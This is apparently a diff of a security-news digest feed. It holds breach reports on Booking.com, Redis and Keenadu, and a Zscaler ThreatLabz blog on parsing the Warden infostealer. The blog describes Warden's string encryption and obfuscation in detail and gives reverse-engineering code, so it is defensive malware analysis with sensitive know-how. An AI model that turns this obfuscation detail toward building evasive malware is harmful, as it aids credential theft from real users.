-Booking.com has not disclosed the name of the affected service provider or the specific types of identification documents and personal information exposed in the breach.
-
-The company stresses that its own systems were not compromised in the incident.
-
-"We would like to assure you that Booking.com’s own systems were not affected by this incident; our systems and platforms remain safe and secure," reads the data breach notification.
-
-The notification says the third-party provider has investigated, remediated, and contained the breach and implemented additional security measures to protect its systems.
-
-Booking.com says it is now monitoring the investigation and the provider's response to reduce the risk of future security incidents.
-
-The company is warning affected individuals to watch for potential phishing and fraud attempts, particularly unsolicited emails, phone calls, and text messages requesting personal information or bank transfers.
-
-Booking.com also recommends that recipients use unique passwords for their online accounts and regularly review their bank and credit card statements, emails, rewards accounts, and tax documents for suspicious activity.
-
-It is currently unclear when the breach occurred, how many individuals were affected, and whether the incident impacts travelers, accommodation partners, or both.
-
-Yesterday, online travel booking platform Hostelworld also disclosed a data breach after attackers exploited a vulnerability in its systems to access guests' contact details and booking information. Customers later reported phishing attempts over WhatsApp using their private reservation details.
-
-BleepingComputer has emailed Booking.com with questions about the breach, including the name of the affected service provider and the number of impacted individuals, and will update this article when we receive a response.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-German drugstore dm discloses Bazaarvoice customer data breach
-
-US Justice Department confirms cyberattack amid AI hacking wave
-
-Luxury watchmaker OMEGA discloses data breach impacting customers
-
-Hostelworld data breach exposes guest bookings, contact details
-
-Hackers breach Redsys payment gateway, 500,000 credit cards exposed
-
-### [Redis suffers security breach exposing customer database backups](https://www.bleepingcomputer.com/news/security/redis-suffers-security-breach-exposing-customer-database-backups/)
-2026-12-17 · Bleeping Computer
-Evidence: press · 2 sources · full text
-
-> The researchers also found evidence that four workflow runs had been deleted, likely to reduce the trace left by the attack
-
-Redis has disclosed a security incident in which attackers gained unauthorized access to its development and software release infrastructure.
-
-As a result, credentials were exposed, and customer database backups were stolen.
-
-The initial compromise occurred on December 13. On the following day, a threat actor compromised GitHub tokens to add malicious workflows to public and internal Redis repositories.
-
-“The workflows ran in internal repositories and exposed a limited number of credentials,” Redis explained.
-
-“We also confirmed that the attacker retrieved 8.4 MB of backup data from a small set of 26 entry-level Redis databases purchased through third-party services in Redis-managed storage.”
-
-Redis identified malicious workflow files in nine public repositories, including projects associated with Redis Search, RedisJSON, and Redis Time Series.
-
-However, the Redis team noted that it has found no signs of tampering with distributed software packages or container images yet.
-
-The project also noted that none of the official Redis client libraries were affected.
-
-Redis is one of the world's most used in-memory data stores, commonly deployed as a database, cache, message broker, and streaming engine.
-
-It is commonly used for caching, real-time applications, task queuing, and session management, offering RAM-based storage that allows for fast read and write operations.
-
-The exposure of 26 customer database backups is relatively limited, considering the number of Redis deployments; however, the compromise of development infrastructure, build systems, and release credentials raises broader software supply chain security concerns.
-
-APT signing key compromised
-
-A StepSecurity report describes an attack involving two compromised engineering accounts: one used to push 27 commits across nine repositories within 15 minutes, and the other interacting with the Redis Cloud Terraform provider repository.
-
-Two malicious workflows targeted a build environment with access to the private signing key used for Redis's APT repository.
-
-This is the key that verifies the package’s authenticity on the APT package manager, commonly used in Debian and Ubuntu-based Linux distributions.
-
-Redis has replaced its package signing key and is instructing users who install or update the software through its official APT and RPM repositories to remove the old trusted key and configure the replacement.
-
-StepSecurity says it has seen no evidence that the attacker attempted to abuse the stolen key as of the time of their report.
-
-The researchers also found evidence that four workflow runs had been deleted, likely to reduce the trace left by the attack.
-
-StepSecurity has also found possible connections to a similar attack against Beancount.io, although it lacks sufficient evidence to attribute both incidents to the same attacker.
-
-Those who installed or updated Redis software on or after December 14 should follow Redis's incident guidance and contact support if they have concerns.
-
-The date was given as a precautionary cutoff, as Redis has found no evidence of package or container image tampering so far.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-HashiCorp GitHub breach exposes keys used to publish software
-
-mSecure password manager hack prompts password reset warnings
-
-24-year-old Oracle24Shell database flaw lets remote hackers run commands
-
-AI-powered attack hijacked DEUTZ SerDia updates to push infostealer
-
-Woolworths reports $180 million sales loss after cyberattacks
-
 ### [Pour one out for our incident response friends](https://blog.talosintelligence.com/pour-one-out-for-our-incident-response-friends/)
 2026-12-17 · Talos Intelligence · Cisco Security
 Evidence: first-party · single source · full text
@@ -5142,70 +6334,6 @@ Evidence: first-party · single source · full text
 > IntroductionMalware configuration parsers have been a critical part of the threat intelligence industry for many years
 
 IntroductionMalware configuration parsers have been a critical part of the threat intelligence industry for many years. Malware analysts automate the extraction of important indicators of compromise (IOCs), such as command-and-control (C2) servers to support incident response teams and deliver threat intelligence faster. In recent years, many public configuration parsers have been released for different malware families, and most rely on similar approaches and techniques. Zscaler ThreatLabz develops its own configuration parsers and, over the years, has built an internal framework and pipeline to support this work.This blog describes how ThreatLabz developed a working configuration parser that extracts the embedded C2 server addresses from the Warden information stealer, along with the challenges encountered during the process. The goal is to help malware analysts build configuration parsers using methods that go beyond typical pattern matching and emulation by combining these techniques with binary lifting and basic binary analysis. The blog also aims to help other analysts avoid the mistakes and pitfalls that ThreatLabz encountered. Key TakeawaysWarden is a Rust-based infostealer that has been sold on Russian-speaking underground forums since July 2026. Warden encrypts its strings, obfuscates constants and control flow, and changes its decryption constants and character set with every build.Brute-forcing keys and emulating code with Unicorn are insufficient to recover Warden's obfuscated string decryption keys.ThreatLabz built a working configuration parser for Warden by combining pattern matching, Unicorn emulation, and the Miasm binary analysis framework.Miasm's constant propagation was able to recover the obfuscated keys after ThreatLabz modified it to track the stack pointer across function calls, follow values through memory, and account for Warden's runtime data. Technical AnalysisThe following sections provide a brief overview of Warden's string decryption routine. Warden's internals are not covered, since it is a relatively simple infostealer. Full source code is not provided for each step, as this blog assumes that the reader is familiar with basic concepts (for example, finding the start and end addresses of a function in a Portable Executable (PE) file). The approach described below was successful for all samples that ThreatLabz detected and analyzed between late October 2026 and early December 2026. Certain parts of this approach could be further optimized, such as through Miasm constant propagation passes.Warden overviewWarden is an infostealer written in Rust that has been sold on Russian-speaking underground forums since July 2026. According to its author, Anthropic's Claude AI models were used to assist with its development as shown in the figure below. Figure 1: Warden’s message box when an analysis environment is detected.Although Warden's current feature set does not include any advanced capabilities, the malware implements several anti-analysis techniques:Junk strings: Each build includes junk strings, possibly in an attempt to evade detection by security products.Junk Windows API calls: Certain samples make unnecessary Windows API calls, possibly in an attempt to evade detection by security products.String encryption: All strings are decrypted at runtime. The next section describes this process in more detail.Control flow obfuscation: Warden obfuscates the control flow of certain functions (for example, the function that initiates C2 communication) by replacing branch instructions with indirect jumps.Constant obfuscation: Constant values are replaced with basic algebraic expressions. Interestingly, not all constants are obfuscated. ThreatLabz assesses with medium confidence that this is due to a flaw in the obfuscation pass used by the developer.String encryption and automation challengesWarden decrypts each string at runtime only when the string is needed, rather than decrypting all strings at once. The decryption process consists of three steps:First, Warden builds a custom 64-character alphabet from a hardcoded seed value and an embedded character set, and uses it to decode the input string. Early samples used the same embedded character set across builds, but in newer samples the seed and the character set change from build to build.Next, Warden decrypts the decoded string using XOR with a keystream that a pseudorandom number generator derives from the string's key. Each string has its own key, which is often obfuscated before being passed to the decryption routine.Finally, Warden decompresses the output using a variant of the LZSS algorithm whose constants (for example, the number of match length bits) differ across builds.These steps introduce two obstacles when automating the extraction and decryption of C2 server addresses:Per-build constants: Warden uses different integer constants in each build, most likely to complicate automation and evade detection based on static signatures such as YARA rules. As a result, a parser must extract these constants from every sample.Obfuscated string keys: Since Warden replaces constants with algebraic expressions, the decryption key of a string may be stored in an obfuscated form. This is not always the case, but a configuration parser must handle it.Before proceeding, it is important to understand how Warden deobfuscates the constant values inside a function. Warden binaries contain a thread-local storage (TLS) section with a set of predefined values. Warden decrypts these values and uses them at runtime to deobfuscate constants. Typically, a single TLS value is used to deobfuscate most of the constants in a function. Alternatively, Warden uses a static variable stored in the binary's data section.In addition, the junk strings spread across a function increase register pressure, which leads to register spilling. As described later, this becomes a critical issue, because the placement of the spilled values affects the deobfuscation of the string decryption keys. These factors further hinder automation by the fact that Rust strings are also not null-terminated and the size of an encrypted string may be unknown due to constant obfuscation.ANALYST NOTE: While this blog was being written, the Warden developer added an extra layer of XOR encryption to the string decryption routine. As a result, the decryption function now accepts an additional key, which is also unique to each string. The XOR-encrypted string is decrypted at a later stage, just before Warden uses it. ThreatLabz assesses that this is another attempt by the developer to hinder automated IOC extraction.C2 storage type and decryption methodsAnother important element is how the C2 server addresses are stored in the binary. ThreatLabz observed the following four different methods:Array of structures: All C2 server addresses are stored in an array of structures that contain all the information required for decryption (encrypted string, size, and decryption key).Inlined decryption: Warden uses the same decryption process as for other strings, but the decryption function is inlined. This introduces two issues. First, the compiler may have folded the decryption key, so the key cannot be extracted and passed directly to the decryption routine, which can be emulated using Unicorn. Second, register spilling makes it impossible to emulate specific parts of the inlined decryption routine in isolation. As a result, the parser must detect the folded key, reverse it, and pass it to the decryption routine when emulating it.Decryption wrapper: This is one of the most common storage and decryption methods. Warden passes the encrypted string, its size, and its decryption key to a wrapper function that calls the decryption routine. ThreatLabz observed this storage and decryption method only in samples with a single embedded C2 server address.Dedicated C2 functions: Each C2 server address is decrypted by a dedicated function (with control flow obfuscation) that calls the string decryption wrapper at the end.Control flow obfuscationWarden obfuscates the control flow of certain functions. This is a well-known technique used by many LLVM-based obfuscators, and it is applied entirely at compile time. As a result, disassemblers and decompilers cannot follow the control flow.Each obfuscated function has its own jump table, which stores offsets used to calculate the address of the next block. At the end of each block, Warden evaluates the block's original branch condition and uses a conditional move instruction to select one of two jump table entries (true/false cases). Although a jump table may contain more than two entries, Warden only uses two of them (the true and false targets of a conditional branch). Even for unconditional jumps, Warden obfuscates the jump table index with a fake calculation. In practice, recovering the original control flow only requires evaluating a true/false condition for each block. An example of Warden’s control flow obfuscation is shown below.Figure 2: Example of Warden’s control flow obfuscation.Although defeating this obfuscation method was not required for the C2 extraction described later, the control flow can be reconstructed by symbolically executing each block with the Miasm framework. One drawback of this approach is that blocks must be re-executed for each new state, since a block reached from different predecessors might receive different register values.Initial approaches and lessons learnedSince the main focus is the extraction of C2 server addresses, the rest of this blog describes how to locate and extract them. Extracting all strings from a binary requires additional steps that are beyond the scope of this blog.The initial approach was kept as simple as possible: statically collect every 8-byte integer in the function that could be a key (by iterating over its assembly instructions) and then brute-force the encrypted string. However, this approach has a major flaw: the decryption key of a string might itself be obfuscated.A naive workaround would be to derive new candidate keys by applying every available arithmetic operation (XOR, ADD, SUB, MUL) to pairs of the collected integers. This is not feasible because the key deobfuscation relies not only on operations between the collected integers, but also on additional constants present in the function. As a result, the number of candidates grows quickly. Every candidate must then be tested by decrypting the string and validating the output. In addition, Warden deobfuscates the string decryption keys during the function's prologue.The next approach used code emulation with the Unicorn engine. The idea was to emulate the first basic blocks from the function's entry point until the first conditional branch and collect every 8-byte integer written along the way. These values should include the deobfuscated keys that Warden later uses to deobfuscate the string decryption keys. However, this approach was still insufficient because the issue described in the previous paragraph persisted.In another attempt, ThreatLabz tried to identify and emulate only the required code blocks, which in theory would address all issues related to register spilling and key detection. The first step was to reconstruct the control flow with Miasm and emulate the code from the function's entry point to the block that calls the network communication function. Once that block was reached, all the required information was collected and passed to an emulation engine that executed the decryption routine. This approach also failed. Identifying the execution path was time-consuming, and when loops were encountered, Unicorn could end up in a hanging state because it had not collected the correct information.A hybrid approach: pattern matching, emulation, and MiasmBefore describing the final approach, the issues encountered so far are summarized below:Each encrypted string has a unique decryption key.The string decryption keys may themselves be obfuscated. Warden deobfuscates them at runtime, usually in the function's prologue.Warden uses TLS values as keys for deobfuscating constants. Warden decrypts these TLS values once at runtime, so the parser must also account for this step.Unicorn emulation alone is insufficient to address these challenges.The decryption routine changes both its constants and its character set per build.To overcome these obstacles, ThreatLabz combined regular expression-based pattern matching, the Unicorn emulation engine, and the Miasm framework. Miasm is an open source binary analysis framework written in Python that can lift machine code into its own intermediate representation (IR), apply optimization passes, and execute code symbolically.At a high level, the approach consists of the following steps:Locate the function of interest and identify its start and end addresses. This function is referred to as the core function for the rest of this blog.Locate the string decryption function. As described later, this function is emulated to decrypt the strings using the extracted values as input.Lift the core function with Miasm.Determine the C2 storage type.Parse the control flow, propagate constants, and extract the encrypted C2 server addresses and their decryption keys.Decrypt the C2 server addresses by emulating the decryption function. Identifying the C2 storage typeThe implementation of the steps outlined above varies depending on the C2 storage type described earlier. The table below summarizes how ThreatLabz identifies each storage type.C2 Storage TypeDetection MethodArray of structsUse pattern matching to extract all the required information (encrypted string pointer, size, and decryption key).Inlined decryptionScan the core function for constant values that appear in the decryption function (for example, the integer used to derive the character set). A match indicates that the decryption routine is inlined in the core function.Decryption wrapperLocate the network communication function and its entry point using pattern matching. Next, find the call to this function within the address range of the core function. Finally, walk backwards through the predecessors of the block that calls the network communication function and stop at the block that calls the string decryption wrapper.Dedicated C2 functionsFollow the same approach as for the decryption wrapper, except that the block of interest is any block that ends with a call through a function pointer.Table 1: Detection methods for each Warden C2 storage type.The first two storage types are relatively straightforward to identify, so the rest of this section focuses on the remaining two.Lifting the core function with MiasmWarden's obfuscation is applied at compile time, so an effective way to counter it is to analyze the code at a similar level of abstraction, using an intermediate representation (IR). For this reason, ThreatLabz used Miasm to lift the binary's code. The main obstacle was how Miasm models function calls. By default, Miasm's lifter_model_call replaces every call with two assignments: the return register (RAX) receives an opaque call_func_ret expression, and the stack pointer (RSP) receives an opaque call_func_stack expression. The latter means that after the first call, every stack access in the function is expressed relative to an unknown value, so the constant propagation pass can no longer track values stored on the stack.In the Windows x64 calling convention, a callee does not adjust the stack pointer on return, so RSP holds the same value before and after a call. Therefore, ThreatLabz overrode Miasm's call_effects method to drop the stack pointer update, as shown in the code snippet below.from miasm.analysis.binary import Container from miasm.analysis.machine import Machine from miasm.core.locationdb import LocationDB from miasm.ir.ir import AssignBlock machine = Machine("x86_64") LifterBase = machine.lifter_model_call class CustomLifter(LifterBase): def call_effects(self, addr, instr): assignblks, extra = super().call_effects(addr, instr) cleaned = [] for blk in assignblks: d = {dst: src for dst, src in blk.items() if dst != self.sp} cleaned.append(AssignBlock(d, blk.instr)) return cleaned, extra loc_db = LocationDB() container = Container.from_string(binary_data, loc_db=loc_db) mdis = machine.dis_engine(container.bin_stream, loc_db=loc_db) asmcfg = mdis.dis_multiblock(func_core_start) lifter = CustomLifter(loc_db) ircfg = lifter.new_ircfg_from_asmcfg(asmcfg)Locating the C2 decryption callOnce the core function has been disassembled and lifted, the parser walks backwards through the predecessors of the block that calls the network communication function. If the preceding block ends with a call through a function pointer, the sample uses dedicated C2 functions. The following Python code snippet performs this check.def are_c2s_in_dedicated_funcs(ircfg: IRCFG, asmcfg: AsmCFG, http_func_caller_addr: int) -> bool: target_lk = next(iter(ircfg.getby_offset(http_func_caller_addr))) target_preds = asmcfg.predecessors(target_lk) if len(target_preds) != 1: return False prev_blk = asmcfg.loc_key_to_block(target_preds[0]) last_blk_line = prev_blk.lines[-1] if last_blk_line.name.upper() != "CALL" or len(last_blk_line.args) != 1: return False target = last_blk_line.args[0] return target.is_mem() and target.size == 64If the check succeeds, the parser continues walking backwards through the disassembled instructions until it finds an instruction that loads a RIP-relative address into a register. Using the Capstone disassembler, this check is expressed in the following code snippet. The loaded address points to the array of function pointers that decrypt each embedded C2 server address.ins.mnemonic == "lea" and ins.operands[0].type == X86_OP_REG and ins.operands[1].type == X86_OP_MEM and "rip" in ins.op_strOnce the array has been located, collecting the encrypted C2 server addresses is straightforward. The parser iterates over the array and emulates each function up to the call to the string decryption wrapper. At that point, the wrapper's arguments contain the encrypted string, its size, and its decryption key.Samples with a single C2 (the decryption wrapper storage type) are identified using the same backwards walk, with one important difference. The parser first locates the start address of the string decryption wrapper and stops at any block that calls it. The predecessor of that block is treated as the block of interest, since it holds all the information required to decrypt the C2. To validate the match, the walk continues to count the number of matches. More than one match indicates that the detection method failed. The backwards iteration stops when it reaches the network key wiping loop. The following code snippet implements this logic.def is_wipe_key_loop(first: instruction_x86) -> bool: if first and first.name.upper() == "MOV" and len(first.args) == 2: dst, src = first.args if dst.is_mem() and src.is_int() and int(src) == 0: addr_text = str(dst.ptr).upper() if "RSP" in addr_text or "RBP" in addr_text: return True return False loc_addr = http_func_caller_addr detected_dec_routines_counter = 0 is_wipe_key_found = False dec_stop_addr = 0 # Random number of iterations, high enough to cover detection for _ in range(20): target = next(iter(ircfg.getby_offset(loc_addr))) target_preds = asmcfg.predecessors(target) asm_block = asmcfg.loc_key_to_block(target) first = asm_block.lines[0] if is_wipe_key_loop(first): is_wipe_key_found = True t = target_preds[0] if len(target_preds) >= 2: pred0_addr = asmcfg.loc_db.get_location_offset(target_preds[0]) pred1_addr = asmcfg.loc_db.get_location_offset(target_preds[1]) if is_wipe_key_found and pred0_addr != loc_addr and pred1_addr != loc_addr: break elif len(target_preds) == 2 and pred0_addr == loc_addr: t = target_preds[1] elif len(target_preds) == 2 and pred1_addr == loc_addr: t = target_preds[0] elif len(target_preds) == 2 and detect_decryption_caller_in_preds(target_preds, asmcfg, dec_func_wrapper_addr): detected_dec_routines_counter += 1 blk = asmcfg.loc_key_to_block(target_preds[0]) dec_stop_lk = target_preds[1] if blk.lines[-1].name.upper() == "JMP" else target_preds[0] dec_stop_addr = asmcfg.loc_db.get_location_offset(dec_stop_lk) loc_addr = asmcfg.loc_db.get_location_offset(t) if not detected_dec_routines_counter or detected_dec_routines_counter > 1 or not dec_stop_addr: print(f"Unexpected number of detected decryption calls: {detected_dec_routines_counter}.")Recovering obfuscated keys with constant propagationAt this stage, the parser has located the data related to C2 decryption, but it may still lack some information because the decryption keys can be obfuscated. The Miasm framework offers a series of analysis passes and optimizations, but several of them come at a significant cost in terms of speed and memory usage, especially for large functions. To minimize this cost, ThreatLabz used Miasm's constant propagation pass (propagate_cst_expr), which is based on symbolic execution and is lighter than Miasm's full static single assignment (SSA) based simplification.The Python code snippets below illustrate this approach. Miasm handles most of the work, but a few points are worth highlighting:Stack variables: By default, Miasm's constant propagation pass only replaces registers (ExprId instances) with their values, and leaves memory reads untouched, even when the symbolic execution engine knows the stored value. Due to register spilling, Warden often keeps keys in stack slots. Therefore, ThreatLabz overrode this behavior so that memory reads that resolve to an integer are also folded.TLS symbols: Miasm does not resolve TLS addresses and values automatically. As a result, these must be mapped manually to the appropriate symbols. This includes the TLS pointer in the Thread Environment Block (TEB), which x64 code reads through the GS segment register (with the values obtained after emulating Warden's TLS decryption).Static variables: Warden uses static variables in its decryption routines, so Miasm must also account for them. To achieve this, an initial constant propagation pass resolves computed addresses (for example, folding 0x10000 + 0x10 into 0x10010). Next, Miasm's load_from_int function replaces memory reads from these constant addresses with the data stored in the binary, using a callback (is_addr_ro_variable) that determines which addresses can be read. Finally, a second constant propagation pass folds any remaining values.import struct from miasm.analysis.cst_propag import propagate_cst_expr from miasm.analysis.data_flow import load_from_int from miasm.arch.x86.regs import all_regs_ids, all_regs_ids_init from miasm.expression.expression import Expr, ExprId, ExprInt, ExprMem, ExprOp def is_addr_ro_variable(bs, addr: int, size: int) -> bool: try: _ = bs.getbytes(addr, size // 8) except IOError: return False return True def miasm_x64_mem_patcher(symbols: dict[Expr, Expr], address: int, value: int) -> None: symbols[ExprMem(ExprInt(address, 64), 64)] = ExprInt(value, 64) def patch_tls_symbols(tls_data: bytes) -> dict[Expr, Expr]: # ThreadLocalStoragePointer address tls_array_addr = 0x10000000 # TLS data address tls_block_addr = 0x20000000 symbols_init = {} for i, r in enumerate(all_regs_ids): symbols_init[r] = all_regs_ids_init[i] gs_init = ExprId("GS_init", 16) tls_array = ExprMem(ExprOp("segm", gs_init, ExprInt(0x58, 64)), 64) symbols_init[tls_array] = ExprInt(tls_array_addr, 64) miasm_x64_mem_patcher(symbols_init, tls_array_addr + 0x30, tls_block_addr) for i in range(0, len(tls_data), 8): cur_num = int.from_bytes(tls_data[i : i + 8], "little") miasm_x64_mem_patcher(symbols_init, tls_block_addr + i, cur_num) return symbols_init tls_symbols_data = patch_tls_symbols(tls_data) # First propagate the global addresses propagate_cst_expr(lifter, ircfg, func_core_start, tls_symbols_data) # Now map them load_from_int(ircfg, container.bin_stream, is_addr_ro_variable) # And propagate again. This should fold any remaining non-folder vars. propagate_cst_expr(lifter, ircfg, func_core_start, tls_symbols_data) irblock = get_block(lifter, ircfg, mdis, target_block_address)The override below replaces Miasm's internal propag_expr_cst method and must be applied before running the constant propagation passes. It folds memory reads that resolve to an integer value, which covers spilled stack slots, as well as the mapped TLS and static variables.import miasm.analysis.cst_propag as cp from miasm.expression.expression import Expr from miasm.expression.simplifications import expr_simp def propag_expr_cst(obj: cp.SymbExecStateFix, expr: Expr) -> Expr: to_propag = {} for element in expr.get_r(mem_read=True): if not (element.is_id() or element.is_mem()): continue value = obj.eval_expr(element) # Fold memory reads when the value is an integer if element.is_mem() and not value.is_int(): continue if obj.is_expr_cst(obj.lifter, value): to_propag[element] = value return expr_simp(expr.replace_expr(to_propag)) cp.SymbExecStateFix.propag_expr_cst = propag_expr_cstDecrypting strings with UnicornAs mentioned earlier, the string decryption process remains largely consistent across builds, but its constant values change. Instead of extracting these values statically from every sample, ThreatLabz emulates the decryption function with the Unicorn engine. As with the previous steps, this requires the following information:The entry point address of the decryption function.The functions to skip during emulation, such as Rust runtime functions and Windows API calls.The location of the decrypted string after emulation.The first two items can be obtained with pattern matching and dynamic checks during emulation.For the third item, the parser needs to know when to stop emulation and which memory address to read to extract the decrypted string. The output location can be identified at the disassembly level by locating the call to Rust's internal function that deallocates raw vectors, followed by the initialization of the output vector, as shown in the figure below.Figure 3: Initialization of the decrypted Warden string vector at the decompiler level.At that point, the parser identifies the register that holds the decrypted string pointer (as shown in the figure below) and reads the string from memory.Figure 4: Initialization of the decrypted Warden string vector at the disassembly level.Finally, because the encrypted string is not null-terminated, its size cannot be determined by reading its contents alone. Therefore, a fixed-size buffer that is large enough to contain the entire encrypted string must be passed to the decryption function. Additionally, to ensure that the code emulation proceeds as expected, any memory allocation calls must be detected and the relevant data must be patched accordingly. This can be accomplished using a Unicorn code hook, as shown in the code snippet below.if (ins.mnemonic == "call" and unicorn_instance.reg_read(UC_X86_REG_R9) == 1 and unicorn_instance.reg_read(UC_X86_REG_R8) == 0): param1 = unicorn_instance.reg_read(UC_X86_REG_RCX) unicorn_instance.mem_map(heap_memory_address, 4096) # Patch the overflow check unicorn_instance.mem_write(param1, b"\x00" * 8) unicorn_instance.mem_write(param1 + 8, heap_memory_address.to_bytes(8, "little")) # Capacity must exceed the input string size unicorn_instance.mem_write(param1 + 16, b'\xFF') ConclusionIn this blog, ThreatLabz demonstrated a practical approach to automating the extraction of C2 server addresses from Warden. Although Warden serves as an example, similar techniques and tools can be applied to other malware families. As malware developers continue to evolve their tactics, including their use of AI and obfuscation tools, malware analysts need to adapt their approaches and combine existing methods with more advanced techniques, such as lifting binary code into an intermediate representation (IR). Zscaler CoverageZscaler’s multilayered cloud security platform detects indicators related to Warden at various levels. The following figure shows detection details for Warden in the Zscaler Cloud Sandbox.Figure 5: Zscaler Cloud Sandbox report for Warden.In addition to sandbox detections, Zscaler’s multilayered cloud security platform detects indicators related to Warden at various levels with the following threat name:Win64.PWS.Warden Indicators Of Compromise (IOCs)SHA256Description4278827f081f297490d6d26d4d84cd0618ce7d7835cef867e3cee587e550f6ccWarden infostealere38566d272c3815254dd202e625dd9b51f552803ca0cb7a7064386058678cd6fWarden infostealer
-
-### [Germany sends Android device alerts to Keenadu malware victims](https://www.bleepingcomputer.com/news/security/germany-sends-android-device-alerts-to-keenadu-malware-victims/)
-2026-12-17 · Bleeping Computer
-Evidence: press · 3 sources · full text
-
-> BSI's disruption of Keenadu's command-and-control infrastructure prevents the attacker from controlling the malware, updating it, or using it to deliver additional malicious...
-
-Germany's Federal Office for Information Security (BSI) has sinkholed the Keenadu Android backdoor communications and is using the malware itself to display pop-up warnings to users with infected devices.
-
-Although the notifications do not remove the malware from affected devices, they alert users to the compromise and help them initiate the disinfection process.
-
-BSI's disruption of Keenadu's command-and-control infrastructure prevents the attacker from controlling the malware, updating it, or using it to deliver additional malicious payloads.
-
-Keenadu is an Android malware strain documented by Kaspersky at the beginning of the year. At the time, the cybersecurity company identified 13,000 infections in its telemetry.
-
-The researchers reported that Keenadu was circulating in the Android ecosystem via firmware images, system applications, and even Google Play apps that amassed 300,000 downloads.
-
-Its most powerful variant gives attackers unrestricted control over infected devices, although the operators primarily focused on advertising fraud at the time.
-
-Keenadu is predominantly found on inexpensive tablets from lesser-known manufacturers, typically Chinese, and is pre-installed either at the factory or at a shipping point.
-
-The BSI said this direct notification action is being taken for the first time, and it does not affect device data or breach people’s privacy, as it involves no remote access to the device.
-
-The operation is being conducted with the agreement of Germany's federal data protection commissioner and the support of Deutsche Telekom Security GmbH.
-
-The agency warned that common virus cleanup methods cannot remove Keenadu malware, as it is embedded in the device's firmware.
-
-The only disinfection method is to install a clean firmware image sourced from the device manufacturer, if trusted, or Google, if available.
-
-It should be noted that generic system images may not work correctly on specific devices, and manufacturer-specific firmware components might lose some or all of their functionality.
-
-Another option is third-party Android distributions, provided they support the specific device.
-
-If the manufacturer is untrustworthy and no independently verified clean firmware is available, returning or replacing the device is the safest option.
-
-BSI advises users who received the alerts to stop using their devices until they find a solution, explore product return options, and change passwords for accounts entered on the device using a different, safe device.
-
-The BSI has previous experience disrupting Android malware in the country.
-
-Two years ago, it disrupted the BadBox malware operation, which was estimated to have infected over 30,000 Android devices sold in Germany.
-
-BleepingComputer has contacted BSI to learn how many devices were affected by Keenadu, and how many received the alert from the agency.
-
-A spokesperson told us that the pop-ups have been displayed on 4,000 devices so far.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-New GhostBroker Android malware uses 133 exploits to root devices
-
-New TZRat Android malware silently livestreams victims’ screens
-
-Google disrupts million-device XCPE Android malware botnet, bans TV box maker
-
-Hackers hijack AOMEI update servers to secretly spread malware
-
-Hackers automate NemesIIS exploitation with self-spreading malware
 
 ### [Agentic telemetry is evolving; are your security detections keeping up?](https://www.elastic.co/security-labs/threat-command/agentic-telemetry-security-detections)
 2026-12-17 · Elastic Security Labs · Elastic Security
@@ -5612,10 +6740,6 @@ About Elastic Security Labs
 Elastic Security Labs is the threat intelligence branch of Elastic Security dedicated to creating positive change in the threat landscape. Elastic Security Labs provides publicly available research on emerging threats with an analysis of strategic, operational, and tactical adversary objectives, then integrates that research with the built-in detection and response capabilities of Elastic Security.
 
 Follow Elastic Security Labs on Twitter @elasticseclabs and check out our research at www.elastic.co/security-labs/.
-
-### [Wimbledon, Liverpool FC and TM Lewin hit by data breach](https://news.google.com/rss/articles/CBMiswFBVV95cUxObnZmbTlhcTl1bkV0SjI3VlBuUG1DdFRJRWs4Z2NkVHJkTWVoVHpXLXg3cTY4RFE3LUlTdzBFNkpWSmhfdmlxYm54b3Y1Y0hmZ0hGbkZ3cXBoRVdYZzZpWUo5S3RpU1FwWDZ3Sm9ON1kteEhiTVd2SUNXVXQ5T000RjdJX3NXYy1BMURlR1RoSFZYRDlCcjY2dS1MT1lHaWpYaTJXQTliRmdiN25fNFZYWnRMZw?oc=5)
-2026-12-17 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
 
 ### [Warning: Phishing Lures Are Posing as Customer Complaints](https://blog.knowbe4.com/warning-phishing-lures-are-posing-as-customer-complaints)
 2026-12-17 · KnowBe4 Blog
@@ -6147,8 +7271,46 @@ The open questions are narrow but real. Nobody has measured what the method cost
 
 And whether the AI companies' private findings, the Foundation's unpublished attack, and Zhang's public result share any mathematics remains unanswered in everything published so far.
 
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Threat Research · Secureworks
+### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
+2026-12-17 · Infosecurity Magazine
+Evidence: press · single source · full text
+
+> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
+
+Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
+
+Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
+
+The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
+
+From Test Results to Build Systems
+
+Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
+
+Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
+
+The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
+
